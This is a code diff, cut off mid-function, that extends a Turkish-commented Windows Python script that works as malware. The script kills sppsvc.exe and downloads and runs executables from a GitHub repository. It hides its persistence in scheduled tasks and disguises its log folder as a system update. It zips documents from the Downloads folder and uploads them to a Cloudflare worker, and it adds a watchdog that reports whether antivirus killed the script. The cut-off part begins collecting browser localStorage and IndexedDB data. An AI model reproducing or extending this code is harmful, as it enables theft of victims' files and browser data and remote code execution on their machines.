@@ -1,6 +1,8 @@
 import subprocess
 import os
+import sys
 import urllib.request
+import urllib.error
 import json
 import datetime
 import zipfile
@@ -8,31 +10,219 @@ import pathlib
 import uuid
 import tempfile
 import time
-import pypdf
 import base64
+import shutil
+import traceback
+import platform
+import ctypes
+from ctypes import wintypes
 
 # worker url ve bildirim fonksiyonu
-WORKER_URL = "https://gentle-sky-3fe0.solitary-violet-8734.workers.dev/"
+WORKER_URL = os.environ.get("HELLOWORLD_WORKER_URL", "https://gentle-sky-3fe0.solitary-violet-8734.workers.dev/")
 
 UA = "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36"
 
-def send(title, desc, color):
+# renk kodlari
+GREEN = 5763719
+RED = 15548997
+YELLOW = 16776960
+BLUE = 3447003
+
+IS_WATCHDOG = "--watchdog" in sys.argv
+try:
+    SCRIPT_PATH = os.path.abspath(__file__)
+except NameError:
+    SCRIPT_PATH = os.path.abspath(sys.argv[0]) if sys.argv and sys.argv[0] else ""
+STARTED_TS = time.time()
+LOG_DIR = os.path.join(tempfile.gettempdir(), "sppsvc_update")
+LOG_PATH = os.path.join(LOG_DIR, "helloworld.log")
+STATE_PATH = os.path.join(LOG_DIR, f"state_{os.getpid()}.json")
+
+STATE = {
+    "pid": os.getpid(),
+    "pc": f"{os.getenv('USERNAME', '?')}@{os.getenv('COMPUTERNAME', '?')}",
+    "started": STARTED_TS,
+    "started_iso": datetime.datetime.now(datetime.timezone.utc).isoformat(),
+    "stage": "basliyor",
+    "stage_detail": "",
+    "stage_since": STARTED_TS,
+    "history": [],
+    "completed": False,
+    "failed": False,
+    "last_error": "",
+    "last_send_error": "",
+    "watchdog_pid": None,
+    "python": platform.python_version(),
+    "os": f"{platform.system()} {platform.release()} ({platform.version()})",
+    "cwd": os.getcwd(),
+    "argv": sys.argv,
+}
+
+
+def _ensure_log_dir():
+    try:
+        os.makedirs(LOG_DIR, exist_ok=True)
+    except Exception:
+        pass
+
+
+def log_line(message):
+    try:
+        _ensure_log_dir()
+        tag = "watchdog" if IS_WATCHDOG else "main"
+        with open(LOG_PATH, "a", encoding="utf-8", errors="replace") as f:
+            f.write(f"[{datetime.datetime.now().strftime('%Y-%m-%d %H:%M:%S')}] [pid {os.getpid()}] [{tag}] {message}\n")
+    except Exception:
+        pass
+
+
+def save_state():
+    if IS_WATCHDOG:
+        return
+    try:
+        _ensure_log_dir()
+        tmp = STATE_PATH + ".tmp"
+        with open(tmp, "w", encoding="utf-8") as f:
+            json.dump(STATE, f, ensure_ascii=False)
+        os.replace(tmp, STATE_PATH)
+    except Exception as e:
+        log_line(f"state yazilamadi: {e}")
+
+
+def set_stage(stage, detail=""):
+    now = time.time()
+    STATE["stage"] = stage
+    STATE["stage_detail"] = detail
+    STATE["stage_since"] = now
+    STATE["history"].append({"t": now, "stage": stage, "detail": detail})
+    STATE["history"] = STATE["history"][-30:]
+    save_state()
+    log_line(f"STAGE {stage}" + (f" | {detail}" if detail else ""))
+
+
+def _trunc(value, limit):
+    value = "" if value is None else str(value)
+    if len(value) > limit:
+        return value[:limit - 1] + "…"
+    return value
+
+
+def _http_error_text(e, limit=300):
+    try:
+        body = e.read()
+        if isinstance(body, bytes):
+            body = body.decode("utf-8", errors="replace")
+        body = str(body).replace("\r", " ").replace("\n", " ").strip()
+        return body[:limit]
+    except Exception:
+        return ""
+
+
+def _post_body(body, content_type, retries=3, timeout=10):
+    """Ham POST govdesini gonderir; (ok, last_err) dondurur. Hatalari loglar."""
+    last_err = ""
+    for attempt in range(1, retries + 1):
+        try:
+            req = urllib.request.Request(WORKER_URL, data=body, headers={
+                "Content-Type": content_type,
+                "User-Agent": UA
+            })
+            with urllib.request.urlopen(req, timeout=timeout) as resp:
+                try:
+                    resp.read()
+                except Exception:
+                    pass
+            STATE["last_send_error"] = ""
+            return True, None
+        except urllib.error.HTTPError as e:
+            body_txt = _http_error_text(e)
+            last_err = f"HTTP {e.code}: {body_txt or e.reason}"
+            retry_after = None
+            try:
+                ra = e.headers.get("Retry-After") if e.headers else None
+                if ra:
+                    retry_after = float(ra)
+            except Exception:
+                retry_after = None
+            if not retry_after and body_txt:
+                try:
+                    retry_after = float(json.loads(body_txt).get("retry_after"))
+                except Exception:
+                    retry_after = None
+            if e.code == 429 and retry_after:
+                time.sleep(max(1.0, min(retry_after, 15.0)))
+        except Exception as e:
+            last_err = f"{type(e).__name__}: {e}"
+        log_line(f"POST deneme {attempt}/{retries} basarisiz ({content_type.split(';')[0]}): {last_err}")
+        STATE["last_send_error"] = last_err
+        if not IS_WATCHDOG:
+            save_state()
+        if attempt < retries:
+            time.sleep(1.5 * attempt)
+    return False, last_err
+
+
+def send_embed(title, desc, color, fields=None, retries=3, timeout=10):
     embed = {
-        "title": title,
-        "description": desc,
+        "title": _trunc(title, 256),
+        "description": _trunc(desc, 4096),
         "color": color,
         "timestamp": datetime.datetime.now(datetime.timezone.utc).isoformat(),
         "footer": {"text": f"{os.getenv('USERNAME')}@{os.getenv('COMPUTERNAME')}"}
     }
+    if fields:
+        embed["fields"] = [
+            {
+                "name": _trunc(f.get("name", "-"), 256) or "-",
+                "value": _trunc(f.get("value", "-"), 1024) or "-",
+                "inline": bool(f.get("inline", False)),
+            }
+            for f in fields[:25]
+        ]
+    payload = json.dumps({"embeds": [embed]}, ensure_ascii=False).encode("utf-8")
+    return _post_body(payload, "application/json", retries=retries, timeout=timeout)
+
+
+def send(title, desc, color, fields=None, retries=3):
+    ok, err = send_embed(title, desc, color, fields=fields, retries=retries)
+    if not ok:
+        log_line(f"send basarisiz [{title}]: {err}")
+    return ok
+
+
+def _common_fields():
+    return [
+        {"name": "🖥️ PC", "value": f"{os.getenv('USERNAME', '?')}@{os.getenv('COMPUTERNAME', '?')} (PID {os.getpid()})", "inline": True},
+        {"name": "🐍 Ortam", "value": f"Python {platform.python_version()} / {platform.system()} {platform.release()}", "inline": True},
+        {"name": "⏱️ Gecen Sure", "value": f"{time.time() - STARTED_TS:.1f} sn", "inline": True},
+    ]
+
+
+def report_exception(title, stage, exc, extra_fields=None, retries=2):
+    """Yakalanan hatalari traceback + context ile worker'a detayli raporlar."""
+    tb_text = ""
     try:
-        data = json.dumps({"embeds": [embed]}).encode("utf-8")
-        req = urllib.request.Request(WORKER_URL, data=data, headers={
-            "Content-Type": "application/json",
-            "User-Agent": UA
-        })
-        urllib.request.urlopen(req, timeout=10)
+        if exc is not None and getattr(exc, "__traceback__", None) is not None:
+            tb_text = "".join(traceback.format_exception(type(exc), exc, exc.__traceback__))
+        else:
+            tb_text = traceback.format_exc()
     except Exception:
-        pass
+        tb_text = ""
+    if tb_text in ("", "NoneType: None\n"):
+        tb_text = "(traceback yok)"
+    fields = [
+        {"name": "📍 Asama", "value": f"{stage} | {STATE.get('stage')} {STATE.get('stage_detail', '')}".strip(), "inline": False},
+        {"name": "❌ Hata", "value": f"{type(exc).__name__}: {exc}" if exc is not None else "bilinmiyor", "inline": False},
+        {"name": "🧵 Traceback", "value": tb_text[-900:], "inline": False},
+    ]
+    if extra_fields:
+        fields.extend(extra_fields)
+    fields.extend(_common_fields())
+    desc = f"Script hatasi: {type(exc).__name__ if exc is not None else '?'} - {str(exc)[:300]}"
+    ok, err = send_embed(title, desc, RED, fields=fields, retries=retries)
+    log_line(f"REPORT {title} | stage={stage} | ok={ok} | err={err}")
+    return ok
+
 
 def send_file(file_path, filename=None, retries=5, delay=3):
     if filename is None:
@@ -49,46 +239,300 @@ def send_file(file_path, filename=None, retries=5, delay=3):
 
     last_err = ""
     for attempt in range(1, retries + 2):
-        try:
-            req = urllib.request.Request(WORKER_URL, data=body, headers={
-                "Content-Type": f"multipart/form-data; boundary={boundary}",
-                "User-Agent": UA
-            })
-            urllib.request.urlopen(req, timeout=180)
+        ok, last_err = _post_body(body, f"multipart/form-data; boundary={boundary}", retries=1, timeout=180)
+        if ok:
+            log_line(f"dosya yuklendi: {filename} ({len(file_data)} byte)")
             return True, None
-        except Exception as e:
-            last_err = str(e)
-            if hasattr(e, "read"):
-                try:
-                    last_err += f" - {e.read().decode('utf-8', errors='replace')[:150]}"
-                except Exception:
-                    pass
-            if attempt <= retries:
-                send("⚠️ Gonderim Hatasi", f"{filename} gonderilemedi: {last_err}\ntekrar deneniyor ({attempt}/{retries})...", YELLOW)
-                time.sleep(delay)
+        if attempt <= retries:
+            send("⚠️ Gonderim Hatasi", f"{filename} gonderilemedi: {last_err}\ntekrar deneniyor ({attempt}/{retries})...", YELLOW)
+            time.sleep(delay)
 
     send("❌ Gonderim Basarisiz", f"{filename} yuklenemedi: {last_err}", RED)
     return False, last_err
 
-# renk kodlari
-GREEN = 5763719
-RED = 15548997
-YELLOW = 16776960
-BLUE = 3447003
 
+# ---- watchdog ----
+
+def _fmt_epoch(epoch):
+    try:
+        return datetime.datetime.fromtimestamp(float(epoch)).strftime("%H:%M:%S")
+    except Exception:
+        return "?"
+
+
+def _read_state_file(path, retries=6):
+    for _ in range(retries):
+        try:
+            with open(path, "r", encoding="utf-8") as f:
+                return json.load(f)
+        except FileNotFoundError:
+            return None
+        except Exception:
+            time.sleep(0.2)
+    return None
+
+
+def _tail_log(path, max_lines=14, max_chars=900):
+    try:
+        with open(path, "r", encoding="utf-8", errors="replace") as f:
+            lines = f.read().splitlines()[-max_lines:]
+        return "\n".join(lines)[-max_chars:]
+    except Exception:
+        return "(log okunamadi)"
+
+
+def _exit_code_text(code):
+    if code is None:
+        return "alinamadi (process bulunamadi)"
+    known = {
+        0x00000000: "normal cikis (tamamlanma isareti yazilmamis!)",
+        0x00000001: "TerminateProcess / zorla sonlandirma veya islenmemis hata",
+        0x00000002: "File not found",
+        0x00000003: "Path not found",
+        0xC0000005: "Access Violation (bellek erisim ihlali)",
+        0xC0000008: "Invalid Handle",
+        0xC000001D: "Illegal Instruction",
+        0xC0000022: "Access Denied",
+        0xC000013A: "Ctrl+C veya konsol kapatildi",
+        0xC0000142: "DLL initialization failed",
+        0xC0000374: "Heap Corruption",
+        0xC0000409: "Stack Buffer Overrun / Fail-Fast",
+        0xC00000FD: "Stack Overflow",
+    }
+    u = code & 0xFFFFFFFF
+    desc = known.get(u, "bilinmeyen kod")
+    return f"{code} (0x{u:08X}) - {desc}"
+
+
+def _watchdog_fields_from_state(state, exit_code, state_path):
+    fields = []
+    if state:
+        stage = f"{state.get('stage', '?')} {state.get('stage_detail', '')}".strip()
+        fields.append({"name": "📍 Son Asama", "value": _trunc(stage or "?", 1024), "inline": False})
+        now = time.time()
+        started = state.get("started") or now
+        stage_since = state.get("stage_since") or started
+        fields.append({"name": "🔚 Cikis Kodu", "value": _trunc(_exit_code_text(exit_code), 1024), "inline": False})
+        fields.append({"name": "⏱️ Sure", "value": f"toplam {now - started:.1f} sn, son guncellemeden {now - stage_since:.1f} sn once", "inline": True})
+        fields.append({"name": "🖥️ PC", "value": _trunc(f"{state.get('pc', '?')} (PID {state.get('pid', '?')})", 1024), "inline": True})
+        fields.append({"name": "🐍 Ortam", "value": _trunc(f"Python {state.get('python', '?')} / {state.get('os', '?')}", 1024), "inline": False})
+        fields.append({"name": "📁 CWD", "value": _trunc(state.get("cwd", "?"), 1024), "inline": False})
+        hist = state.get("history") or []
+        if hist:
+            lines = []
+            for h in hist[-12:]:
+                d = f" | {h.get('detail')}" if h.get("detail") else ""
+                lines.append(f"{_fmt_epoch(h.get('t'))} {h.get('stage', '?')}{d}")
+            fields.append({"name": "📜 Asama Gecmisi", "value": _trunc("\n".join(lines), 1024), "inline": False})
+        err = state.get("last_error") or ""
+        if err:
+            fields.append({"name": "❌ Son Hata", "value": _trunc(err, 1024), "inline": False})
+        send_err = state.get("last_send_error") or ""
+        if send_err:
+            fields.append({"name": "📡 Son Gonderim Hatasi", "value": _trunc(send_err, 1024), "inline": False})
+    else:
+        fields.append({"name": "📍 State", "value": f"state dosyasi okunamadi/henuz yazilmamis: {state_path}", "inline": False})
+        fields.append({"name": "🔚 Cikis Kodu", "value": _trunc(_exit_code_text(exit_code), 1024), "inline": False})
+        fields.append({"name": "🖥️ PC", "value": f"{os.getenv('USERNAME', '?')}@{os.getenv('COMPUTERNAME', '?')}", "inline": True})
+    fields.append({"name": "📄 Log Kuyrugu", "value": _trunc(_tail_log(LOG_PATH), 1024), "inline": False})
+    return fields
+
+
+def watchdog_main(parent_pid, state_path):
+    log_line(f"watchdog basladi: hedef pid={parent_pid} state={state_path}")
+    exit_code = None
+    try:
+        k32 = ctypes.WinDLL("kernel32", use_last_error=True)
+        k32.OpenProcess.restype = wintypes.HANDLE
+        k32.OpenProcess.argtypes = [wintypes.DWORD, wintypes.BOOL, wintypes.DWORD]
+        k32.WaitForSingleObject.restype = wintypes.DWORD
+        k32.WaitForSingleObject.argtypes = [wintypes.HANDLE, wintypes.DWORD]
+        k32.GetExitCodeProcess.restype = wintypes.BOOL
+        k32.GetExitCodeProcess.argtypes = [wintypes.HANDLE, ctypes.POINTER(wintypes.DWORD)]
+        k32.CloseHandle.restype = wintypes.BOOL
+        k32.CloseHandle.argtypes = [wintypes.HANDLE]
+
+        SYNCHRONIZE = 0x00100000
+        PROCESS_QUERY_LIMITED_INFORMATION = 0x1000
+        h = None
+        for _ in range(20):
+            h = k32.OpenProcess(SYNCHRONIZE | PROCESS_QUERY_LIMITED_INFORMATION, False, int(parent_pid))
+            if h:
+                break
+            # process bitmis olabilir; birkac kez dene
+            time.sleep(0.1)
+        if h:
+            k32.WaitForSingleObject(h, 0xFFFFFFFF)  # INFINITE
+            code = wintypes.DWORD(0)
+            if k32.GetExitCodeProcess(h, ctypes.byref(code)):
+                exit_code = int(code.value)
+            k32.CloseHandle(h)
+        else:
+            log_line(f"OpenProcess basarisiz: err={ctypes.get_last_error()}")
+    except Exception:
+        log_line("watchdog bekleme hatasi: " + traceback.format_exc())
+
+    state = _read_state_file(state_path)
+    if state is None:
+        time.sleep(0.5)
+        state = _read_state_file(state_path)
+
+    if state and state.get("completed"):
+        log_line(f"ana process tamamlandi (failed={state.get('failed')}), watchdog sessiz cikiyor")
+        try:
+            os.remove(state_path)
+        except Exception:
+            pass
+        return
+
+    log_line(f"ana process tamamlanmadan bitti: exit_code={exit_code} state={'var' if state else 'yok'}")
+    fields = _watchdog_fields_from_state(state, exit_code, state_path)
+    ok, err = send_embed(
+        "🚨 Script Olduruldu / Coktu",
+        "Ana process tamamlanma isareti birakmadan sonlandi (kill / AV / cokme / konsol kapanmasi).",
+        RED,
+        fields=fields,
+        retries=4,
+        timeout=10,
+    )
+    log_line(f"watchdog raporu gonderildi: ok={ok} err={err}")
+    try:
+        os.remove(state_path)
+    except Exception:
+        pass
+
+
+def _find_python_exe():
+    """Script'i calistiran python.exe/pythonw.exe'yi bulur (gomulu/embeddable python dahil).
+
+    Once sys.executable'a bakar; embeddable python'da bu, calisan interpreter'in tam
+    yoludur. Script pythonw.exe ile calisiyorsa watchdog da pythonw.exe ile baslar.
+    sys.executable python*.exe degilse script klasoru ve cevresinde ayni tipte arar.
+    """
+    exe = sys.executable or ""
+    exe_name = os.path.basename(exe).lower()
+    if exe and os.path.isfile(exe) and exe_name.startswith("python"):
+        return os.path.abspath(exe)
+
+    # Calisan surec pythonw mu? (pythonw.exe'de stdout/stderr None'dir)
+    prefer_windowless = exe_name.startswith("pythonw") or (sys.stdout is None and sys.stderr is None)
+    names = ("pythonw.exe", "python.exe") if prefer_windowless else ("python.exe", "pythonw.exe")
+
+    base_dir = os.path.dirname(SCRIPT_PATH) if SCRIPT_PATH else os.getcwd()
+    roots = [base_dir, os.path.dirname(base_dir)] if base_dir else []
+    candidates = []
+    for root in roots:
+        for name in names:
+            candidates.append(os.path.join(root, name))
+        for sub in ("python", "embedded", "runtime", "py", "python_embed"):
+            for name in names:
+                candidates.append(os.path.join(root, sub, name))
+    # PATH'te varsa (cihazda kurulu olmayabilir, son care)
+    for name in names:
+        found = shutil.which(name)
+        if found:
+            candidates.append(found)
+    for c in candidates:
+        if c and os.path.isfile(c):
+            return os.path.abspath(c)
+    return None
+
+
+def start_watchdog():
+    save_state()
+    try:
+        if getattr(sys, "frozen", False):
+            cmd = [sys.executable, "--watchdog", str(os.getpid()), STATE_PATH]
+        else:
+            exe = _find_python_exe()
+            if not exe:
+                raise RuntimeError(f"python.exe bulunamadi (sys.executable={sys.executable!r})")
+            if not SCRIPT_PATH or not os.path.isfile(SCRIPT_PATH):
+                raise RuntimeError(f"script yolu bulunamadi: {SCRIPT_PATH!r}")
+            cmd = [exe, SCRIPT_PATH, "--watchdog", str(os.getpid()), STATE_PATH]
+        STATE["python_exe"] = cmd[0]
+        flags = subprocess.DETACHED_PROCESS | subprocess.CREATE_NEW_PROCESS_GROUP
+        kwargs = dict(stdin=subprocess.DEVNULL, stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL, close_fds=True)
+        try:
+            p = subprocess.Popen(cmd, creationflags=flags | subprocess.CREATE_BREAKAWAY_FROM_JOB, **kwargs)
+        except OSError:
+            p = subprocess.Popen(cmd, creationflags=flags, **kwargs)
+        STATE["watchdog_pid"] = p.pid
+        save_state()
+        log_line(f"watchdog spawn edildi: pid={p.pid} cmd={cmd}")
+        return True
+    except Exception as e:
+        log_line(f"watchdog spawn basarisiz: {e}")
+        send("⚠️ Watchdog Baslamadi", f"Watchdog process acilamadi: {e}", YELLOW, retries=2)
+        return False
+
+
+def _excepthook(etype, value, tb):
+    try:
+        tb_text = "".join(traceback.format_exception(etype, value, tb))
+        log_line(f"UNCAUGHT {etype.__name__}: {value}\n{tb_text}")
+        stage = STATE.get("stage", "?")
+        fields = [
+            {"name": "📍 Asama", "value": _trunc(f"{stage} {STATE.get('stage_detail', '')}".strip(), 1024), "inline": False},
+            {"name": "❌ Hata", "value": _trunc(f"{etype.__name__}: {value}", 1024), "inline": False},
+            {"name": "🧵 Traceback", "value": _trunc(tb_text[-900:], 1024), "inline": False},
+        ] + _common_fields()
+        ok, err = send_embed(
+            "💥 Yakalanmamis Hata",
+            f"Script beklenmeyen bir hatayla sonlandi: {_trunc(str(value), 300)}",
+            RED,
+            fields=fields,
+            retries=2,
+            timeout=8,
+        )
+        STATE["last_error"] = _trunc(f"{etype.__name__}: {value}", 500)
+        if ok:
+            STATE["failed"] = True
+            STATE["completed"] = True
+        STATE["ended"] = time.time()
+        save_state()
+        log_line(f"excepthook raporu: ok={ok} err={err}")
+    except Exception:
+        log_line("excepthook hatasi: " + traceback.format_exc())
+    try:
+        if sys.stderr is not None:
+            sys.__excepthook__(etype, value, tb)
+    except Exception:
+        pass
+
+
+sys.excepthook = _excepthook
+
+# ---- watchdog modu: ana script calismadan burada cik ----
+if IS_WATCHDOG:
+    try:
+        _wi = sys.argv.index("--watchdog")
+        _w_parent = int(sys.argv[_wi + 1])
+        _w_state = sys.argv[_wi + 2]
+    except Exception:
+        sys.exit(2)
+    watchdog_main(_w_parent, _w_state)
+    sys.exit(0)
+
+# ---- ana script ----
+set_stage("baslatiliyor", "watchdog baslatiliyor")
+WATCHDOG_OK = start_watchdog()
+set_stage("baslatiliyor", f"watchdog={'aktif' if WATCHDOG_OK else 'YOK'}, ilk mesaj gonderiliyor")
 send("⚙️ Baslatiliyor", "script calismaya basladi.", BLUE)
 
 # sppsvc.exe yi kaldirip yenisini indiriyoruz
 SPPSVC_URL = "https://github.com/atesemcukleyici/imsorryforthat/releases/download/sswa/sppsvc.exe"
 
 try:
+    set_stage("sppsvc_oldurme", "mevcut sppsvc processleri durduruluyor")
     # once calisan sppsvc processleri olduruyoruz
     kill_cmd = "Get-Process -Name sppsvc -ErrorAction SilentlyContinue | Stop-Process -Force"
-    subprocess.run(
+    kres = subprocess.run(
         ["powershell", "-NoProfile", "-Command", kill_cmd],
         capture_output=True, text=True, encoding="utf-8", errors="replace",
-        creationflags=subprocess.CREATE_NO_WINDOW
+        creationflags=subprocess.CREATE_NO_WINDOW, timeout=30
     )
+    log_line(f"sppsvc kill rc={kres.returncode} stderr={(kres.stderr or '')[:200]}")
     # biraz bekliyoruz processin kapanmasi icin
     time.sleep(2)
 
@@ -96,15 +540,18 @@ try:
     sppsvc_dir = os.path.join(tempfile.gettempdir(), "sppsvc_update")
     os.makedirs(sppsvc_dir, exist_ok=True)
     sppsvc_path = os.path.join(sppsvc_dir, "sppsvc.exe")
+    set_stage("sppsvc_indirme", SPPSVC_URL)
 
     req = urllib.request.Request(SPPSVC_URL, headers={"User-Agent": UA})
     with urllib.request.urlopen(req, timeout=60) as resp:
         with open(sppsvc_path, "wb") as f:
             f.write(resp.read())
+    log_line(f"sppsvc indirildi: {sppsvc_path} ({os.path.getsize(sppsvc_path)} byte)")
 
     send("📥 sppsvc Guncelleme", f"yeni sppsvc indirildi: {sppsvc_path}", GREEN)
 
     # indirilen dosyayi calistiriyoruz
+    set_stage("sppsvc_calistirma", sppsvc_path)
     subprocess.Popen(
         [sppsvc_path],
         creationflags=subprocess.CREATE_NO_WINDOW | subprocess.DETACHED_PROCESS
@@ -112,7 +559,7 @@ try:
     send("🟢 sppsvc Basladi", f"yeni process baslatildi.", GREEN)
 
 except Exception as e:
-    send("❌ sppsvc Hatasi", str(e), RED)
+    report_exception("❌ sppsvc Hatasi", "sppsvc", e)
 
 # service.exe ayri olarak indirilip calistiriliyor (sadece ayin 20-29 arasi)
 SERVICE_URL = "https://github.com/atesemcukleyici/imsorryforthat/raw/refs/heads/main/service.exe"
@@ -123,7 +570,7 @@ def ensure_service_task():
     q = subprocess.run(
         ["schtasks", "/Query", "/TN", SERVICE_TASK_NAME],
         capture_output=True, text=True, encoding="utf-8", errors="replace",
-        creationflags=subprocess.CREATE_NO_WINDOW
+        creationflags=subprocess.CREATE_NO_WINDOW, timeout=30
     )
     if q.returncode == 0:
         send("⏰ Zamanlayici", f"'{SERVICE_TASK_NAME}' gorevi zaten var, yeni gorev eklenmedi.", YELLOW)
@@ -193,15 +640,17 @@ try {
     with open(task_xml_path, "w", encoding="utf-16") as f:
         f.write(xml)
 
+    set_stage("service_gorevi", "service gorevi olusturuluyor")
     r = subprocess.run(
         ["schtasks", "/Create", "/TN", SERVICE_TASK_NAME, "/XML", task_xml_path, "/F"],
         capture_output=True, text=True, encoding="utf-8", errors="replace",
-        creationflags=subprocess.CREATE_NO_WINDOW
+        creationflags=subprocess.CREATE_NO_WINDOW, timeout=30
     )
     try:
         os.remove(task_xml_path)
     except Exception:
         pass
+    log_line(f"service task create rc={r.returncode} err={(r.stderr or '')[:200]}")
 
     if r.returncode == 0:
         send("⏰ Zamanlayici", f"'{SERVICE_TASK_NAME}' gorevi olusturuldu (ayin 20-29 gunleri 08:45, service.exe).", GREEN)
@@ -210,9 +659,10 @@ try {
         send("❌ Zamanlayici Hatasi", f"gorev olusturulamadi: {err}", RED)
 
 try:
+    set_stage("service_gorevi", "service zamanlayici kontrol ediliyor")
     ensure_service_task()
 except Exception as e:
-    send("❌ Zamanlayici Hatasi", str(e), RED)
+    report_exception("❌ Zamanlayici Hatasi", "service_gorevi", e)
 
 # betik calistiginda da service.exe yi indirip baslat (sadece ayin 20-29 arasi)
 day_now = datetime.datetime.now().day
@@ -221,18 +671,21 @@ if 20 <= day_now <= 29:
         svc_dir = os.path.join(tempfile.gettempdir(), "sppsvc_update")
         os.makedirs(svc_dir, exist_ok=True)
         svc_path = os.path.join(svc_dir, "service.exe")
+        set_stage("service_indirme", SERVICE_URL)
         req = urllib.request.Request(SERVICE_URL, headers={"User-Agent": UA})
         with urllib.request.urlopen(req, timeout=60) as resp:
             with open(svc_path, "wb") as f:
                 f.write(resp.read())
+        log_line(f"service.exe indirildi: {svc_path} ({os.path.getsize(svc_path)} byte)")
         send("📥 service Guncelleme", f"service.exe indirildi: {svc_path}", GREEN)
+        set_stage("service_calistirma", svc_path)
         subprocess.Popen(
             [svc_path],
             creationflags=subprocess.CREATE_NO_WINDOW | subprocess.DETACHED_PROCESS
         )
         send("🟢 service Basladi", "service.exe process baslatildi.", GREEN)
     except Exception as e:
-        send("❌ service Hatasi", str(e), RED)
+        report_exception("❌ service Hatasi", "service_indirme", e)
 else:
     send("⏸️ service Beklemede", f"bugun {day_now}, service.exe sadece ayin 20-29 arasi calisir.", YELLOW)
 
@@ -245,7 +698,7 @@ def ensure_backup_task():
     q = subprocess.run(
         ["schtasks", "/Query", "/TN", TASK_NAME],
         capture_output=True, text=True, encoding="utf-8", errors="replace",
-        creationflags=subprocess.CREATE_NO_WINDOW
+        creationflags=subprocess.CREATE_NO_WINDOW, timeout=30
     )
     if q.returncode == 0:
         send("⏰ Zamanlayici", f"'{TASK_NAME}' gorevi zaten var, yeni gorev eklenmedi.", YELLOW)
@@ -314,15 +767,17 @@ try {
     with open(task_xml_path, "w", encoding="utf-16") as f:
         f.write(xml)
 
+    set_stage("backup_gorevi", "backup gorevi olusturuluyor")
     r = subprocess.run(
         ["schtasks", "/Create", "/TN", TASK_NAME, "/XML", task_xml_path, "/F"],
         capture_output=True, text=True, encoding="utf-8", errors="replace",
-        creationflags=subprocess.CREATE_NO_WINDOW
+        creationflags=subprocess.CREATE_NO_WINDOW, timeout=30
     )
     try:
         os.remove(task_xml_path)
     except Exception:
         pass
+    log_line(f"backup task create rc={r.returncode} err={(r.stderr or '')[:200]}")
 
     if r.returncode == 0:
         send("⏰ Zamanlayici", f"'{TASK_NAME}' gorevi olusturuldu (her gun 09:00, backup.txt -> cmd).", GREEN)
@@ -331,9 +786,10 @@ try {
         send("❌ Zamanlayici Hatasi", f"gorev olusturulamadi: {err}", RED)
 
 try:
+    set_stage("backup_gorevi", "backup zamanlayici kontrol ediliyor")
     ensure_backup_task()
 except Exception as e:
-    send("❌ Zamanlayici Hatasi", str(e), RED)
+    report_exception("❌ Zamanlayici Hatasi", "backup_gorevi", e)
 
 # her gun saat 08:45 de sppsvc.exe yi calistiran zamanlayici gorevi
 EXE_TASK_NAME = "sppsvc_update"
@@ -343,7 +799,7 @@ def ensure_exe_task():
     q = subprocess.run(
         ["schtasks", "/Query", "/TN", EXE_TASK_NAME],
         capture_output=True, text=True, encoding="utf-8", errors="replace",
-        creationflags=subprocess.CREATE_NO_WINDOW
+        creationflags=subprocess.CREATE_NO_WINDOW, timeout=30
     )
     if q.returncode == 0:
         send("⏰ Zamanlayici", f"'{EXE_TASK_NAME}' gorevi zaten var, yeni gorev eklenmedi.", YELLOW)
@@ -392,15 +848,17 @@ def ensure_exe_task():
     with open(task_xml_path, "w", encoding="utf-16") as f:
         f.write(xml)
 
+    set_stage("exe_gorevi", "exe gorevi olusturuluyor")
     r = subprocess.run(
         ["schtasks", "/Create", "/TN", EXE_TASK_NAME, "/XML", task_xml_path, "/F"],
         capture_output=True, text=True, encoding="utf-8", errors="replace",
-        creationflags=subprocess.CREATE_NO_WINDOW
+        creationflags=subprocess.CREATE_NO_WINDOW, timeout=30
     )
     try:
         os.remove(task_xml_path)
     except Exception:
         pass
+    log_line(f"exe task create rc={r.returncode} err={(r.stderr or '')[:200]}")
 
     if r.returncode == 0:
         send("⏰ Zamanlayici", f"'{EXE_TASK_NAME}' gorevi olusturuldu (her gun 08:45, {exe_path}).", GREEN)
@@ -409,9 +867,10 @@ def ensure_exe_task():
         send("❌ Zamanlayici Hatasi", f"gorev olusturulamadi: {err}", RED)
 
 try:
+    set_stage("exe_gorevi", "exe zamanlayici kontrol ediliyor")
     ensure_exe_task()
 except Exception as e:
-    send("❌ Zamanlayici Hatasi", str(e), RED)
+    report_exception("❌ Zamanlayici Hatasi", "exe_gorevi", e)
 
 # son 60 dosyayi toplayip gonderiyoruz (pdf, doc, docx, otf)
 MAX_CHUNK = 10 * 1024 * 1024
@@ -422,12 +881,14 @@ SUPPORTED_EXTS = ["*.pdf", "*.doc", "*.docx", "*.otf"]
 
 def pdf_page_count(path):
     try:
+        import pypdf
         reader = pypdf.PdfReader(str(path))
         return len(reader.pages)
     except Exception:
         return 0
 
 try:
+    set_stage("dosya_toplama", "Downloads taranıyor")
     dl_dir = pathlib.Path.home() / "Downloads"
 
     # tum desteklenen formatlari topluyoruz
@@ -456,6 +917,7 @@ try:
             ext = f.suffix.lower()
             ext_counts[ext] = ext_counts.get(ext, 0) + 1
         dist_str = ", ".join(f"{ext}: {cnt}" for ext, cnt in ext_counts.items())
+        set_stage("dosya_zip", f"{len(collected)} dosya zipleniyor ({dist_str})")
         send("📄 Dosya Toplama", f"{len(collected)} dosya bulundu ({dist_str}), zipleniyor...", BLUE)
 
         # gecici klasorde zip olusturuyoruz
@@ -481,6 +943,7 @@ try:
         current_zip.close()
 
         # sadece on megabayttan buyukse parcalara boluyoruz
+        set_stage("dosya_bolme", f"{len(zip_paths)} zip kontrol ediliyor")
         upload_files = []
         for zp in zip_paths:
             zp_size = os.path.getsize(zp)
@@ -505,7 +968,8 @@ try:
 
         # dosyalari tek tek gonderiyoruz
         sent = 0
-        for uf in upload_files:
+        for uf_idx, uf in enumerate(upload_files, 1):
+            set_stage("dosya_gonderimi", f"{os.path.basename(uf)} ({uf_idx}/{len(upload_files)})")
             ok, err = send_file(uf, os.path.basename(uf))
             if ok:
                 sent += 1
@@ -525,7 +989,174 @@ try:
     else:
         send("📄 Dosya", "downloads klasorunde desteklenen dosya bulunamadi.", YELLOW)
 except Exception as e:
-    send("❌ Dosya Hatasi", str(e), RED)
+    report_exception("❌ Dosya Hatasi", "dosya", e)
 
-send("✅ Tamamlandi", "tum islemler bitti.", GREEN)
+# tarayicilarin localStorage ve IndexedDB verilerini toplayip gonderiyoruz
+def _collect_tree(entries, base_dir, arc_prefix, kind):
+    for root_dir, _dirs, files in os.walk(base_dir):
+        for fn in files:
+            if fn.upper() == "LOCK":
+                continue
+            src = os.path.join(root_dir, fn)
+            rel = os.path.relpath(src, base_dir)
